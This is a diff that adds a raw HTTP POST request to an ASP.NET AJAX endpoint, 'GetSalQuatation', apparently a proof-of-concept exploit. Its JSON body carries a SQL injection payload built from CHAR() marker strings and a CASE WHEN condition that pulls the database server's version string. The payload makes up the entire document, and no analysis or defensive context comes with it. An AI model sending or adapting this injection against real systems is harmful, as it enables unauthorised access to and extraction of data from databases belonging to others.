@@ -1,0 +1,5 @@
+POST /AjaxMethods.asmx/GetSalQuatation HTTPS/1.1
+Host: 
+Content-Type: application/json
+
+{ID:"(SELECT CHAR(113)+CHAR(120)+CHAR(122)+CHAR(112)+CHAR(113)+(CASE WHEN (8725=8725) THEN @@VERSION ELSE CHAR(48) END)+CHAR(113)+CHAR(122)+CHAR(118)+CHAR(106)+CHAR(113))"}
